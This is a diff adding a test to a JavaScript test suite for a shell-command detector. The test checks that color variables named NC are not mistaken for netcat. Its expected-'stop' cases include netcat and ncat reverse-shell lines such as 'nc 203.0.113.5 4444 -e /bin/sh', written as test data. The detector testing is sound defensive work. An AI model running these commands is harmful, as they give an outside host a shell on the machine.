@@ -161,3 +161,9 @@ test('harmless coded parts can not push a bad one out of view', async () => {
   await answers([list(11)], ['stop']);
   await answers([list(60)], ['stop', 'blind']);
 });
+
+// NC is a common name for "no color" in shell scripts, and nc is also a tool that can hand over a computer
+test('colors in a script are not mistaken for nc', async () => {
+  await answers(["NC='\\033[0m'; echo -e \"hi\"", "RED='\\033[0;31m'\nNC='\\033[0m'\necho -e \"${RED}no${NC}\"", 'nc -zv example.com 80; echo -e done'], ['none']);
+  await answers(['nc 203.0.113.5 4444 -e /bin/sh', 'nc.exe -nv 203.0.113.5 44 -e cmd.exe', 'nc -e /bin/sh 203.0.113.5 4', 'ncat 203.0.113.5 4 -e cmd', '/bin/nc 203.0.113.5 44 -c bash', 'nc 203.0.113.5 44 \\\n  -e /bin/sh'], ['stop']);
+});
